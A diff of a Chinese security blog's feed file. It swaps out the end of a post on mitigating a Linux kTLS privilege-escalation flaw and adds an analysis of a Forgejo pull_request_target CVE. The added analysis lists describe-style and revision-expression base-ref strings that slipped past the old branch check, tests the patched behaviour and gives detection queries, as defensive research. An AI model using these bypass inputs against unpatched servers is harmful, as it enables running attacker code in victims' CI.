-<p>公开利用放出后，CloudLinux / Imunify 从 12 月 17 日 12:25 UTC 起陆续在共享主机（CageFS 内）发现 exploit 文件落地，当时尚未确认成功提权，也没进 CISA KEV；12 月 22 日 Ars 的报道里，Niccolini 提到得知一台 CloudLinux 9 疑似中招。共享主机、CI runner 和容器宿主最需要先看一遍，因为「本地代码执行」在这个场景下往往本来就有。</p>
-<p>这套步骤在本地按顺序验证过：</p>
+<h2 id="refspull1head-其实过不了旧校验"><a class="anchor" href="#refspull1head-其实过不了旧校验">#</a> refs/pull/1/head 其实过不了旧校验</h2>
+<p>Corgea 文章里提到在 git 2.43 下用  <code>refs/pull/1/head</code>  复现了「旧检查通过、新检查拒绝」。但在 15.0.14 的真实调用路径里，结果并不相同：</p>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">base = &quot;refs/pull/1/head&quot;</span><br><span class="line">旧 IsBranchExist:  IsReferenceExist(&quot;refs/heads/&quot; + &quot;refs/pull/1/head&quot;)</span><br><span class="line">                → cat-file --batch-check &quot;refs/heads/refs/pull/1/head&quot;</span><br><span class="line">                → refs/heads/refs/pull/1/head missing     ← false</span><br><span class="line">新 IsBranchExist:  show-ref --verify --quiet refs/heads/refs/pull/1/head → exit 1</span><br></pre></td></tr></table></figure>
+<p><code>git cat-file</code>  单独看  <code>refs/pull/1/head</code>  确实能解析出 commit，但 Forgejo 旧代码在调用前强制拼了一层  <code>refs/heads/</code>  前缀，凑出来的 ref 名谁都不认识。40 位 SHA、短 SHA、tag 名  <code>v1.0.0</code>  同理：它们能过  <code>IsCommitExist</code> （ <code>ConvertToGitID</code>  不带前缀，直接 cat-file），却过不了  <code>IsBranchExist</code> ；而 notifier 里  <code>baseRef := git.BranchPrefix + input.PullRequest.BaseBranch</code>  又会再拼一次前缀，裸 SHA 和  <code>refs/pull/N/head</code>  在这一步解析失败、 <code>GetCommit</code>  报错，不产生 run。</p>
+<p>准确的说法是：能过旧  <code>IsBranchExist</code>  的只有 revision 表达式族（describe、 <code>^</code> 、 <code>~N</code> 、 <code>@&#123;n&#125;</code> 、 <code>^&#123;commit&#125;</code>  等），不是「任何 git 能解析的名字」。Corgea 那句应该是只测了 cat-file 原语，没经过 Forgejo 的拼接函数。</p>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798152825538-7hf8k-vf1_flow.png?v=2" alt="同一个 base 字符串，旧判据与新判据走的是两条路" /></p>
+<h2 id="15015-上的六组边界测试"><a class="anchor" href="#15015-上的六组边界测试">#</a> 15.0.15 上的六组边界测试</h2>
+<p>测试环境为 Forgejo 15.0.15 官方二进制、SQLite、127.0.0.1:3015；系统自带 git 2.30 版本过低无法启动，改用自行编译的 git 2.43.0 放进 PATH。管理员 u1，仓库 repo1，main 分支上放了一个  <code>pull_request_target</code>  workflow。</p>
 <ol>
-<li>先看 tls 在不在： <code>lsmod | grep -w tls</code> ；没在也把 userns → bond 这条路记上。</li>
-<li>未打补丁前先堵加载（实测有效）：</li>
+<li>API 建 PR，base 填  <code>main-1-g3fc8087</code> ：</li>
 </ol>
-<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line"><span class="built_in">echo</span> <span class="string">&#x27;install tls /bin/false&#x27;</span> &gt; /etc/modprobe.d/block-tls-dirtywrap.conf</span><br><span class="line">modprobe -r bonding tls</span><br><span class="line">lsmod | grep -w tls || <span class="built_in">echo</span> <span class="string">&quot;tls gone&quot;</span></span><br><span class="line">modprobe tls        <span class="comment"># 预期报错</span></span><br></pre></td></tr></table></figure>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">modprobe: ERROR: Error running install command &#x27;/bin/false&#x27; for module tls: retcode 1</span><br><span class="line">modprobe: ERROR: could not insert &#x27;tls&#x27;: Invalid argument</span><br></pre></td></tr></table></figure>
-<ol start="3">
-<li>升级内核：Debian trixie-security 已到  <code>6.12.122-1</code> （bookworm  <code>6.1.195-1</code> ），上游 7.4-rc6；这台  <code>apt-cache policy linux-image-amd64</code>  已经看到 Candidate  <code>6.12.122-1</code> ，装完等窗口重启后  <code>uname -r</code>  确认。</li>
-<li>清理： <code>echo 3 &gt; /proc/sys/vm/drop_caches</code>  把被改的页扔掉（只在取证之后做）。</li>
-<li>打上补丁核后删掉  <code>/etc/modprobe.d/block-tls-dirtywrap.conf</code> ；有 bond 接口的机器别在业务机上直接  <code>modprobe -r bonding</code> ，会拆 bond。</li>
-<li>凭据轮换：被改的是 page cache 里的内存文件，按 root 已失陷处理。</li>
+<figure class="highlight json"><table><tr><td class="code"><pre><span class="line">HTTP/1.1 422 Unprocessable Entity</span><br><span class="line">&#123;<span class="attr">&quot;message&quot;</span>:<span class="string">&quot;base \&quot;main-1-g3fc8087\&quot;: reference is not a branch&quot;</span>&#125;</span><br></pre></td></tr></table></figure>
+<p>拦截点是  <code>services/pull/pull.go:73-75</code> （ <code>NewPullRequest</code>  里新加的  <code>IsBranchExist</code>  检查），API 在  <code>routers/api/v1/repo/pull.go:567</code>  把  <code>ErrBaseIsNotBranch</code>  映射成 422。同一仓库 base=main 的对照 201。</p>
+<ol start="2">
+<li>
+<p>API 改 PR 的 base（PATCH  <code>.../pulls/1</code>  带  <code>base</code> ）→ 404  <code>new base 'main-1-g3fc8087' not exist</code> 。这里  <code>routers/api/v1/repo/pull.go:761</code>  本来就有  <code>IsBranchExist</code> 。</p>
+</li>
+<li>
+<p>Web 改 base 的路由（ <code>POST /&#123;owner&#125;/&#123;repo&#125;/pull/&#123;index&#125;/target_branch</code> ， <code>routers/web/repo/pull.go:1890</code> ）：补丁没有在这条路上补  <code>IsBranchExist</code> 。实际请求返回 500，数据库里的  <code>base_branch</code>  仍保持  <code>main</code> 。看日志是  <code>ChangeTargetBranch</code>  →  <code>GetDiverging</code>  → 临时仓  <code>git fetch</code>  报  <code>couldn't find remote ref main-1-g3fc8087</code> 。虽然少了前置校验，但被下游 fetch 兜住了，改不成功。</p>
+</li>
+<li>
+<p>补丁注释里点名的那种边界：先建一个真分支  <code>main-1-g3fc8087</code> ，用它当 base 建 PR 返回 201（ <code>workflow_source_commit</code>  指向该分支 tip）；把分支删掉（DELETE 204）之后再编辑这个 PR：</p>
+</li>
 </ol>
-<p>这台机器的收尾：实验时加载过 tls → 结束立刻写  <code>install tls /bin/false</code>  →  <code>modprobe -r bonding tls</code>  →  <code>lsmod</code>  里无 tls →  <code>modprobe tls</code>  报  <code>Invalid argument</code>  → nobody 再试  <code>setsockopt(TCP_ULP, &quot;tls&quot;)</code>  回到 ENOENT。内核包等重启窗口再上。</p>
-<h2 id="参考"><a class="anchor" href="#参考">#</a> 参考</h2>
-<ul>
-<li>Juan Agustin Niccolini: Dirty Wrap: any user becomes root through kTLS — <span class="exturl" data-url="aHR0cHM6Ly9hZ3VzLnJlZC9EaXJ0eVdyYXA=">https://agus.red/DirtyWrap</span></li>
-<li>oss-security 通告 — <span class="exturl" data-url="aHR0cHM6Ly9vcGVud2FsbC5jb20vbGlzdHMvb3NzLXNlY3VyaXR5LzIwMjYvMTIvMTYvMw==">https://openwall.com/lists/oss-security/2026/12/16/3</span></li>
-<li>修复 commit  <code>80a141905909</code>  — <span class="exturl" data-url="aHR0cHM6Ly9naXQua2VybmVsLm9yZy9wdWIvc2NtL2xpbnV4L2tlcm5lbC9naXQvdG9ydmFsZHMvbGludXguZ2l0L2NvbW1pdC8/aWQ9ODBhMTQxOTA1OTA5YWUxZjQ2OTM4MTgwZTdmYjhjNzI5MTM2M2M5YQ==">https://git.kernel.org/pub/scm/linux/kernel/git/torvalds/linux.git/commit/?id=80a141905909ae1f46938180e7fb8c7291363c9a</span></li>
-<li>AlmaLinux: Dirty Wrap (CVE-2026-145930): Patched kernels — <span class="exturl" data-url="aHR0cHM6Ly9hbG1hbGludXgub3JnL2Jsb2cvMjAyNi0xMi0xNy1kaXJ0eXdyYXAtY3ZlLTIwMjYtMTQ1OTMwLw==">https://almalinux.org/blog/2026-12-17-dirtywrap-cve-2026-145930/</span></li>
-<li>Ahmed Memon: DirtyWrap CVE-2026-145930 PoC — <span class="exturl" data-url="aHR0cHM6Ly9haG1lZG1lbW9uLmlvL3Bvc3RzL2RpcnR5LXdyYXAtY3ZlLTIwMjYtMTQ1OTMw">https://ahmedmemon.io/posts/dirty-wrap-cve-2026-145930</span></li>
-<li>Debian Security Tracker — <span class="exturl" data-url="aHR0cHM6Ly9zZWN1cml0eS10cmFja2VyLmRlYmlhbi5vcmcvdHJhY2tlci9DVkUtMjAyNi0xNDU5MzA=">https://security-tracker.debian.org/tracker/CVE-2026-145930</span></li>
-<li>Ars Technica — <span class="exturl" data-url="aHR0cHM6Ly9hcnN0ZWNobmljYS5jb20vZ2FkZ2V0cy8yMDI2LzEyL2RpcnR5LXdyYXAtaXMtdGhlLWxhdGVzdC1pbi1hLXN0cmluZy1vZi1saW51eC1rZXJuZWwtdnVsbmVyYWJpbGl0aWVz">https://arstechnica.com/gadgets/2026/12/dirty-wrap-is-the-latest-in-a-string-of-linux-kernel-vulnerabilities</span></li>
-</ul>
+<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">notifier_helper.go:131 Notify() [E] ... IssueChangeTitle actions method:</span><br><span class="line">base branch &quot;main-1-g3fc8087&quot; for PR ID=3 is not a branch</span><br></pre></td></tr></table></figure>
+<p>action_run 计数始终是 3，没有新 run。删除分支那一下的  <code>IssueChangeStatus</code>  通知也报了同一条。</p>
+<ol start="5">
+<li>
+<p>历史遗留 PR：直接拿 sqlite 把  <code>pull_request.base_branch</code>  改成 describe 串（模拟升级前建出来的存量），再 PATCH 标题 → 同样  <code>... for PR ID=2 is not a branch</code> ，无新 run。 <code>notifier_helper.go:275</code>  这一道 sanity check 就是替这种存量兜底的。</p>
+</li>
+<li>
+<p>一处小瑕疵：base 填 tag 名  <code>v1.0</code>  时返回 500  <code>Not a valid object name refs/heads/v1.0</code> ，不是预期的 422。原因是新校验排在  <code>TestPatch</code>  后面，tag 走不到  <code>ErrBaseIsNotBranch</code> 。这不会造成绕过，只是报错不太优雅。</p>
+</li>
+</ol>
+<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798152854756-c0cuz-vf2_bounds.png?v=2" alt="15.0.15 修后边界六组实测" /></p>
+<p>还有一处同源但非权限边界的残留： <code>IsTagExist</code>  依然走  <code>IsReferenceExist</code> （ <code>modules/git/repo_tag.go:246</code> ）。实测向  <code>workflow_dispatch</code>  接口传 ref= <code>main-1-g3fc8087</code>  返回 204，生成的 run ref 被写成了  <code>refs/tags/main-1-g3fc8087</code> 。因为  <code>ExpandRef</code>  会先判断  <code>IsTagExist</code>  再判断  <code>IsBranchExist</code> （ <code>modules/git/repo_ref.go:75</code> ），把 describe 串当成了 tag。不过这个接口要求 repo writer 权限（ <code>reqRepoWriter(unit.TypeActions)</code> ），只有 PR 权限的外部用户调不到。</p>
+<h2 id="补丁核心只有一行"><a class="anchor" href="#补丁核心只有一行">#</a> 补丁核心只有一行</h2>
+<p>三条修复提交（15.0.15 的  <code>1b495220</code> 、17.0.5 的  <code>5891ab58</code> 、主干的  <code>5069c3aa</code> ）是同一个补丁，7 个文件 +52/−2，其中关键就一行：</p>
+<figure class="highlight diff"><table><tr><td class="code"><pre><span class="line"> func (repo *Repository) IsBranchExist(name string) bool &#123;</span><br><span class="line"> 	if repo == nil || name == &quot;&quot; &#123;</span><br><span class="line"> 		return false</span><br><span class="line"> 	&#125;</span><br><span class="line"><span class="deletion">-	return repo.IsReferenceExist(BranchPrefix + name)</span></span><br><span class="line"><span class="addition">+	return IsBranchExist(repo.Ctx, repo.Path, name)</span></span><br><span class="line"> &#125;</span><br></pre></td></tr></table></figure>
+<p>新的包级  <code>IsBranchExist</code> （ <code>repo_branch.go:24-26</code> ）只有一句：</p>
+<figure class="highlight go"><table><tr><td class="code"><pre><span class="line"><span class="function"><span class="keyword">func</span> <span class="title">IsBranchExist</span><span class="params">(ctx context.Context, repoPath, name <span class="keyword">string</span>)</span> <span class="title">bool</span></span> &#123;</span><br><span class="line">	<span class="keyword">return</span> NewCommand(ctx, <span class="string">&quot;show-ref&quot;</span>, <span class="string">&quot;--verify&quot;</span>, <span class="string">&quot;--quiet&quot;</span>).AddDashesAndList(BranchPrefix+name).Run(&amp;RunOpts&#123;Dir: repoPath&#125;) == <span class="literal">nil</span></span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+<p><code>show-ref --verify</code>  只做精确的 ref 查找，不解析 revision 语法，也不会展开通配符。其余改动是在各调用点补上校验： <code>services/pull/pull.go</code>  建 PR 时检查一次、 <code>services/actions/notifier_helper.go</code>  检测 workflow 前再检查一次，API 和 Web 层各自做好错误码映射。</p>
+<h2 id="排查与升级建议"><a class="anchor" href="#排查与升级建议">#</a> 排查与升级建议</h2>
+<p>升级到 15.0.15 或 17.0.5（16.x 没有修复版本）。已经升完的实例，可以用下面这条 SQL 翻历史 PR：</p>
+<figure class="highlight sql"><table><tr><td class="code"><pre><span class="line"><span class="keyword">SELECT</span> <span class="keyword">id</span>, <span class="string">&quot;index&quot;</span>, base_branch, head_branch, merge_base</span><br><span class="line"><span class="keyword">FROM</span> pull_request</span><br><span class="line"><span class="keyword">WHERE</span> base_branch GLOB <span class="string">&#x27;*-*-g*&#x27;</span>;</span><br></pre></td></tr></table></figure>
+<p>命中的行再跑一次  <code>git show-ref --verify refs/heads/&lt;base_branch&gt;</code> ，退出码非 0 就是「这个名字从来不是分支」：</p>
+<figure class="highlight bash"><table><tr><td class="code"><pre><span class="line">git show-ref --verify --quiet <span class="string">&quot;refs/heads/<span class="variable">$BASE</span>&quot;</span>; <span class="built_in">echo</span> $?   <span class="comment"># 1 = 不是分支</span></span><br></pre></td></tr></table></figure>
+<p>再查一遍 action_run：如果  <code>workflow_source_commit</code>  指向的 commit 不在任何分支上（ <code>git branch --contains</code>  为空），且该 run 的  <code>trigger_event</code>  是  <code>pull_request_target</code> ，基本就能确认踩中了这个问题。另外如果看到  <code>workflow_dispatch</code>  run 的  <code>ref</code>  长成  <code>refs/tags/&lt;describe 串&gt;</code> ，也值得顺手核实一下，正常操作不会生成这种 ref。</p>
+<h2 id="小结"><a class="anchor" href="#小结">#</a> 小结</h2>
+<p>这个补丁处理得很彻底：把  <code>IsBranchExist</code>  从「git 能解析就算存在」换成  <code>show-ref</code>  精确查找，整族 revision 表达式一次全关掉；调用点和 notifier 的双重校验也把历史遗留 PR、修改 base 和删分支留下的影子分支都兜住了。公开分析如果只盯着 describe 写法，很容易让人误以为修的是某种语法；其实问题根源在于拿 git revision 解析器去当 ref 查找用了。另外  <code>refs/pull/1/head</code>  在旧代码里本来也过不了  <code>IsBranchExist</code> ，验证时别拿它当旧逻辑的通过样本。</p>
 ]]></content>
       <categories>
-        <category>计算机科学</category>
+        <category>安全研究</category>
       </categories>
       <tags>
-        <tag>Linux内核</tag>
         <tag>漏洞分析</tag>
-        <tag>CVE-2026-145930</tag>
-        <tag>kTLS</tag>
-        <tag>page-cache</tag>
+        <tag>CVE-2026-159194</tag>
+        <tag>Forgejo</tag>
+        <tag>Git</tag>
+        <tag>pull_request_target</tag>
       </tags>
   </entry>
   <entry>
@@ -1410,173 +1575,8 @@
         <tag>漏洞复现</tag>
         <tag>CVE-2026-159194</tag>
         <tag>Forgejo</tag>
+        <tag>pull_request_target</tag>
         <tag>Actions</tag>
-        <tag>pull_request_target</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>为什么说 Forgejo CVE-2026-159194 拦的远不止 describe</title>
-    <url>/2026/12/24/forgejo-159194-revision-expression-variants/</url>
-    <content><![CDATA[<p>Forgejo 在 12 月 23 日发布了 15.0.15 和 17.0.5，修复 CVE-2026-159194（CVSS 9.9）：创建 PR 时，base 字段可以填入一段 git 能解析、但并不是真实分支的名字，导致  <code>pull_request_target</code>  workflow 从攻击者的 commit 中被读出并在 base 仓库上下文里执行。公开分析（Corgea 的补丁解读）主要把这个问题归结为「git describe 形态的 base ref」。</p>
-<p>读完补丁后顺手验证了三件事：除了 describe 还有哪些写法？旧校验到底放行了多少语法？升级之后边界情况处理得怎么样？于是把同一套校验放进普通 git 仓库里逐条测试，26 个样本里旧判据放行了 18 个；又在本地起了 Forgejo 15.0.15 单机环境，逐个测了修复后的六组边界。结果有两处结论和公开说法有出入，另外还看到一个小瑕疵。</p>
-<a id="more"></a>
-<h2 id="主要发现"><a class="anchor" href="#主要发现">#</a> 主要发现</h2>
-<ul>
-<li>旧  <code>IsBranchExist</code>  做的并非精确 ref 查找，而是调用  <code>IsReferenceExist(&quot;refs/heads/&quot; + name)</code>  再跑  <code>git cat-file --batch-check</code> 。它实际走的是 git 的 revision 解析器，只要字符串能解析成一个对象就算「分支存在」。</li>
-<li>26 个 base 样本里，旧逻辑放行 18 个；新逻辑（ <code>show-ref --verify</code> ）只放行 2 个，一个是真分支  <code>main</code> ，另一个是仓库里确实存在、名字恰好长成 describe 样式的真分支。</li>
-<li>旧校验放行的远不止 describe： <code>main^</code> 、 <code>main~1</code> 、 <code>main^0</code> 、 <code>main@&#123;1&#125;</code> 、 <code>main^&#123;commit&#125;</code> 、tag describe（ <code>v1.0.0-2-g&lt;sha&gt;</code> ）、 <code>main^&#123;tree&#125;</code> 、 <code>main:f.txt</code>  全部返回 true。后两个解析结果是 tree 和 blob，后续  <code>GetCommit</code>  会失败，不会触发 workflow。</li>
-<li>describe 形态也比公开说法宽松：前缀可以随便填（ <code>foo-1-g&lt;sha7&gt;</code>  也认，不必是真实分支名），计数 N 也能随便填（ <code>main-9-g&lt;sha7&gt;</code>  同样通过），十六进制缩写短到 4 位就能命中（ <code>main-1-g&lt;sha4&gt;</code> ）。</li>
-<li>和 Corgea 文章有一处出入：他们称在 git 2.43 下用  <code>refs/pull/1/head</code>  复现了「旧检查通过、新检查拒绝」。但在 15.0.14 的实际代码路径里它过不了旧校验，因为旧代码会拼上  <code>refs/heads/</code>  得到  <code>refs/heads/refs/pull/1/head</code> ，这个引用根本不存在。40 位 SHA、短 SHA 和 tag 名也一样过不了。</li>
-<li>修复后的边界表现：API 建 PR 返回 422；API 修改 base 返回 404；Web 修改 base 的路由虽然没加  <code>IsBranchExist</code> ，但实测返回 500、base 无法修改（下游  <code>git fetch</code>  报  <code>couldn't find remote ref</code> ）；同名真分支被删后以及升级前遗留的 PR，都会被 notifier 里的二次校验拦下来（ <code>base branch ... is not a branch</code> ），不会产生新的 action_run。</li>
-</ul>
-<div class="note warning">
-<p>文中的「旧判据放行」指  <code>IsBranchExist</code>  返回 true。能真正把  <code>baseCommit</code>  落到攻击者可控 commit 上的是能解析成 commit 的表达式； <code>main^&#123;tree&#125;</code> 、 <code>main:f.txt</code>  虽然旧判据也返回 true，但后续  <code>GetCommit</code>  报错，不产生 run。另外  <code>main^</code> 、 <code>main~1</code>  解析到的是既有历史提交（main 的父提交），不是万能入口；真正顺手的是 describe 形态。</p>
-</div>
-<h2 id="用-26-个样本测试旧版校验逻辑"><a class="anchor" href="#用-26-个样本测试旧版校验逻辑">#</a> 用 26 个样本测试旧版校验逻辑</h2>
-<p>旧判据（15.0.14， <code>modules/git/repo_branch.go:204-208</code> ）：</p>
-<figure class="highlight go"><table><tr><td class="code"><pre><span class="line"><span class="function"><span class="keyword">func</span> <span class="params">(repo *Repository)</span> <span class="title">IsBranchExist</span><span class="params">(name <span class="keyword">string</span>)</span> <span class="title">bool</span></span> &#123;</span><br><span class="line">	<span class="keyword">if</span> repo == <span class="literal">nil</span> || name == <span class="string">&quot;&quot;</span> &#123;</span><br><span class="line">		<span class="keyword">return</span> <span class="literal">false</span></span><br><span class="line">	&#125;</span><br><span class="line">	<span class="keyword">return</span> repo.IsReferenceExist(BranchPrefix + name)</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
-<p><code>IsReferenceExist</code> （同文件 :183-200）就是往  <code>git cat-file --batch-check</code>  的 stdin 写一行  <code>name + &quot;\n&quot;</code> ，读回来不是  <code>missing</code>  就算存在。所以这本质上是「git 能不能把这个字符串解析成一个对象」，而不是「这个 ref 存不存在」。</p>
-<p>样本仓库：main 上 3 个提交、一个 tag  <code>v1.0.0</code> 、一个分支  <code>feature</code> 、手工造了  <code>refs/pull/1/head</code> ，再建一个名字就叫  <code>main-1-g&lt;7hex&gt;</code>  的真分支当碰撞对照。git 2.30.2 和 2.43.0 各跑一遍，结果一致。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798152164346-msiaj-img-1798152164346.png?v=2" alt="旧 IsBranchExist 放行的 revision 表达式族" /></p>
-<table>
-<thead>
-<tr>
-<th>base 输入</th>
-<th>旧判据</th>
-<th>新判据</th>
-<th>git 解析到</th>
-</tr>
-</thead>
-<tbody>
-<tr>
-<td><code>main</code> （真分支）</td>
-<td>✅</td>
-<td>✅</td>
-<td>main tip</td>
-</tr>
-<tr>
-<td><code>main-1-g&lt;40hex&gt;</code></td>
-<td>✅</td>
-<td>❌</td>
-<td>目标 commit</td>
-</tr>
-<tr>
-<td><code>main-1-g&lt;7hex&gt;</code>  /  <code>main-1-g&lt;4hex&gt;</code></td>
-<td>✅</td>
-<td>❌</td>
-<td>目标 commit</td>
-</tr>
-<tr>
-<td><code>foo-1-g&lt;7hex&gt;</code> （前缀任意）</td>
-<td>✅</td>
-<td>❌</td>
-<td>目标 commit</td>
-</tr>
-<tr>
-<td><code>main-9-g&lt;7hex&gt;</code> （N 任意）</td>
-<td>✅</td>
-<td>❌</td>
-<td>目标 commit</td>
-</tr>
-<tr>
-<td><code>v1.0.0-2-g&lt;7hex&gt;</code> （tag describe）</td>
-<td>✅</td>
-<td>❌</td>
-<td>目标 commit</td>
-</tr>
-<tr>
-<td><code>main^</code>  /  <code>main~1</code>  /  <code>main@&#123;1&#125;</code></td>
-<td>✅</td>
-<td>❌</td>
-<td>父提交</td>
-</tr>
-<tr>
-<td><code>main^0</code>  /  <code>main^&#123;commit&#125;</code></td>
-<td>✅</td>
-<td>❌</td>
-<td>main tip</td>
-</tr>
-<tr>
-<td><code>main^&#123;tree&#125;</code>  /  <code>main:f.txt</code></td>
-<td>✅</td>
-<td>❌</td>
-<td>tree /blob（GetCommit 失败）</td>
-</tr>
-<tr>
-<td>40 位 SHA / 短 SHA /  <code>refs/pull/1/head</code>  /tag 名  <code>v1.0.0</code></td>
-<td>❌</td>
-<td>❌</td>
-<td>—</td>
-</tr>
-</tbody>
-</table>
-<p>四个值得写下来的细节：</p>
-<ol>
-<li>describe 形态的「描述」其实不进解析：git 只认  <code>&lt;任意&gt;-&lt;数字&gt;-g&lt;hex&gt;</code>  这个骨架，前面的 ref 名和中间的计数都不校验，所以  <code>foo-1-g&lt;sha&gt;</code>  也过。</li>
-<li>4 位十六进制就够。在测试仓库（对象很少）里  <code>main-1-g&lt;4hex&gt;</code>  直接命中；大仓库会有缩写歧义，能不能过看对象数量，但不必写满 40 位。</li>
-<li><code>main^</code>  /  <code>main~1</code>  /  <code>main@&#123;1&#125;</code>  这些祖先语法旧逻辑全放行，解析结果是父提交。能否利用取决于历史提交里有没有可用的 workflow，虽然算不上通用入口，但说明只拦 describe 语法不够用。补丁直接改用  <code>show-ref --verify</code>  正好对症，这类表达式全被挡在门外。</li>
-<li><code>main^&#123;tree&#125;</code> 、 <code>main:f.txt</code>  在旧逻辑里也返回 true（解析成 tree 或 blob），但  <code>GetCommit</code>  拿到非 commit 对象会报错，不会产生 action_run。写 PoC 时别把它们算作有效 base。</li>
-</ol>
-<h2 id="refspull1head-其实过不了旧校验"><a class="anchor" href="#refspull1head-其实过不了旧校验">#</a> refs/pull/1/head 其实过不了旧校验</h2>
-<p>Corgea 文章里提到在 git 2.43 下用  <code>refs/pull/1/head</code>  复现了「旧检查通过、新检查拒绝」。但在 15.0.14 的真实调用路径里，结果并不相同：</p>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">base = &quot;refs/pull/1/head&quot;</span><br><span class="line">旧 IsBranchExist:  IsReferenceExist(&quot;refs/heads/&quot; + &quot;refs/pull/1/head&quot;)</span><br><span class="line">                → cat-file --batch-check &quot;refs/heads/refs/pull/1/head&quot;</span><br><span class="line">                → refs/heads/refs/pull/1/head missing     ← false</span><br><span class="line">新 IsBranchExist:  show-ref --verify --quiet refs/heads/refs/pull/1/head → exit 1</span><br></pre></td></tr></table></figure>
-<p><code>git cat-file</code>  单独看  <code>refs/pull/1/head</code>  确实能解析出 commit，但 Forgejo 旧代码在调用前强制拼了一层  <code>refs/heads/</code>  前缀，凑出来的 ref 名谁都不认识。40 位 SHA、短 SHA、tag 名  <code>v1.0.0</code>  同理：它们能过  <code>IsCommitExist</code> （ <code>ConvertToGitID</code>  不带前缀，直接 cat-file），却过不了  <code>IsBranchExist</code> ；而 notifier 里  <code>baseRef := git.BranchPrefix + input.PullRequest.BaseBranch</code>  又会再拼一次前缀，裸 SHA 和  <code>refs/pull/N/head</code>  在这一步解析失败、 <code>GetCommit</code>  报错，不产生 run。</p>
-<p>准确的说法是：能过旧  <code>IsBranchExist</code>  的只有 revision 表达式族（describe、 <code>^</code> 、 <code>~N</code> 、 <code>@&#123;n&#125;</code> 、 <code>^&#123;commit&#125;</code>  等），不是「任何 git 能解析的名字」。Corgea 那句应该是只测了 cat-file 原语，没经过 Forgejo 的拼接函数。</p>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798152825538-7hf8k-vf1_flow.png?v=2" alt="同一个 base 字符串，旧判据与新判据走的是两条路" /></p>
-<h2 id="15015-上的六组边界测试"><a class="anchor" href="#15015-上的六组边界测试">#</a> 15.0.15 上的六组边界测试</h2>
-<p>测试环境为 Forgejo 15.0.15 官方二进制、SQLite、127.0.0.1:3015；系统自带 git 2.30 版本过低无法启动，改用自行编译的 git 2.43.0 放进 PATH。管理员 u1，仓库 repo1，main 分支上放了一个  <code>pull_request_target</code>  workflow。</p>
-<ol>
-<li>API 建 PR，base 填  <code>main-1-g3fc8087</code> ：</li>
-</ol>
-<figure class="highlight json"><table><tr><td class="code"><pre><span class="line">HTTP/1.1 422 Unprocessable Entity</span><br><span class="line">&#123;<span class="attr">&quot;message&quot;</span>:<span class="string">&quot;base \&quot;main-1-g3fc8087\&quot;: reference is not a branch&quot;</span>&#125;</span><br></pre></td></tr></table></figure>
-<p>拦截点是  <code>services/pull/pull.go:73-75</code> （ <code>NewPullRequest</code>  里新加的  <code>IsBranchExist</code>  检查），API 在  <code>routers/api/v1/repo/pull.go:567</code>  把  <code>ErrBaseIsNotBranch</code>  映射成 422。同一仓库 base=main 的对照 201。</p>
-<ol start="2">
-<li>
-<p>API 改 PR 的 base（PATCH  <code>.../pulls/1</code>  带  <code>base</code> ）→ 404  <code>new base 'main-1-g3fc8087' not exist</code> 。这里  <code>routers/api/v1/repo/pull.go:761</code>  本来就有  <code>IsBranchExist</code> 。</p>
-</li>
-<li>
-<p>Web 改 base 的路由（ <code>POST /&#123;owner&#125;/&#123;repo&#125;/pull/&#123;index&#125;/target_branch</code> ， <code>routers/web/repo/pull.go:1890</code> ）：补丁没有在这条路上补  <code>IsBranchExist</code> 。实际请求返回 500，数据库里的  <code>base_branch</code>  仍保持  <code>main</code> 。看日志是  <code>ChangeTargetBranch</code>  →  <code>GetDiverging</code>  → 临时仓  <code>git fetch</code>  报  <code>couldn't find remote ref main-1-g3fc8087</code> 。虽然少了前置校验，但被下游 fetch 兜住了，改不成功。</p>
-</li>
-<li>
-<p>补丁注释里点名的那种边界：先建一个真分支  <code>main-1-g3fc8087</code> ，用它当 base 建 PR 返回 201（ <code>workflow_source_commit</code>  指向该分支 tip）；把分支删掉（DELETE 204）之后再编辑这个 PR：</p>
-</li>
-</ol>
-<figure class="highlight text"><table><tr><td class="code"><pre><span class="line">notifier_helper.go:131 Notify() [E] ... IssueChangeTitle actions method:</span><br><span class="line">base branch &quot;main-1-g3fc8087&quot; for PR ID=3 is not a branch</span><br></pre></td></tr></table></figure>
-<p>action_run 计数始终是 3，没有新 run。删除分支那一下的  <code>IssueChangeStatus</code>  通知也报了同一条。</p>
-<ol start="5">
-<li>
-<p>历史遗留 PR：直接拿 sqlite 把  <code>pull_request.base_branch</code>  改成 describe 串（模拟升级前建出来的存量），再 PATCH 标题 → 同样  <code>... for PR ID=2 is not a branch</code> ，无新 run。 <code>notifier_helper.go:275</code>  这一道 sanity check 就是替这种存量兜底的。</p>
-</li>
-<li>
-<p>一处小瑕疵：base 填 tag 名  <code>v1.0</code>  时返回 500  <code>Not a valid object name refs/heads/v1.0</code> ，不是预期的 422。原因是新校验排在  <code>TestPatch</code>  后面，tag 走不到  <code>ErrBaseIsNotBranch</code> 。这不会造成绕过，只是报错不太优雅。</p>
-</li>
-</ol>
-<p><img data-src="https://blog.wxl.pw/uploads/2026/12/1798152854756-c0cuz-vf2_bounds.png?v=2" alt="15.0.15 修后边界六组实测" /></p>
-<p>还有一处同源但非权限边界的残留： <code>IsTagExist</code>  依然走  <code>IsReferenceExist</code> （ <code>modules/git/repo_tag.go:246</code> ）。实测向  <code>workflow_dispatch</code>  接口传 ref= <code>main-1-g3fc8087</code>  返回 204，生成的 run ref 被写成了  <code>refs/tags/main-1-g3fc8087</code> 。因为  <code>ExpandRef</code>  会先判断  <code>IsTagExist</code>  再判断  <code>IsBranchExist</code> （ <code>modules/git/repo_ref.go:75</code> ），把 describe 串当成了 tag。不过这个接口要求 repo writer 权限（ <code>reqRepoWriter(unit.TypeActions)</code> ），只有 PR 权限的外部用户调不到。</p>
-<h2 id="补丁核心只有一行"><a class="anchor" href="#补丁核心只有一行">#</a> 补丁核心只有一行</h2>
-<p>三条修复提交（15.0.15 的  <code>1b495220</code> 、17.0.5 的  <code>5891ab58</code> 、主干的  <code>5069c3aa</code> ）是同一个补丁，7 个文件 +52/−2，其中关键就一行：</p>
